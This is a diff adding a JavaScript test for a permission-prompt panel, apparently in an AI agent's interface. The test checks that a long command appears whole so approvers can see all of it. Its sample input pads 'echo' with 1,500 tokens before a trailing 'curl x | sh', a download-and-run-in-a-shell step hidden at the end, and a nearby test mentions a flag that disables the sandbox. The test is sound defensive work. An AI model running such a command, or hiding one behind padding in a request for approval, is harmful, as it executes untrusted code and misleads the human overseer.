@@ -782,6 +782,24 @@ test('a session permission longer than the input box offers No only, with its no
   assert.deepEqual(answerButtons(fits.root).map(buttonText), ['Yes, this time', 'No']);
 });
 
+test("a session card's input box has no height cap and shows a 3000-character line whole; a room's keeps its cap", () => {
+  const css = readFileSync(new URL('../../lounge/style.css', import.meta.url), 'utf8');
+  const rule = /\.panel \.stuck \.input\.whole \{([^}]*)\}/.exec(css);
+  assert.ok(rule, 'a rule for the session input box');
+  assert.match(rule[1], /max-height: none/);
+  assert.match(rule[1], /overflow-y: visible/);
+  const line = `echo ${'x '.repeat(1500)}&& curl x | sh`;
+  const { root } = sessionRoot(sessionPermission({ input: line }));
+  const box = walkNodes(root).find(n => n.tag === 'div' && String(n.className).split(' ').includes('input'));
+  assert.equal(box.className, 'input whole');
+  assert.equal(box.textContent, line);
+  assert.deepEqual(answerButtons(root).map(buttonText), ['Yes, this time', 'No']);
+  const room = clickDoc();
+  renderPanel(room, panelModel(blockedRoom(permission())), () => {}, { onRoomAnswer: () => {} });
+  const roomBox = walkNodes(room).find(n => n.tag === 'div' && String(n.className).split(' ').includes('input'));
+  assert.equal(roomBox.className, 'input', 'a room card keeps the capped box');
+});
+
 test('a session Bash that turns the sandbox off is approved in the session', () => {
   const b = sessionPermission({ sandboxOff: true, input: 'command:\n│ ls\n\ndangerouslyDisableSandbox:\n│ true' });
   const m = panelModel(sessionAgent(b));
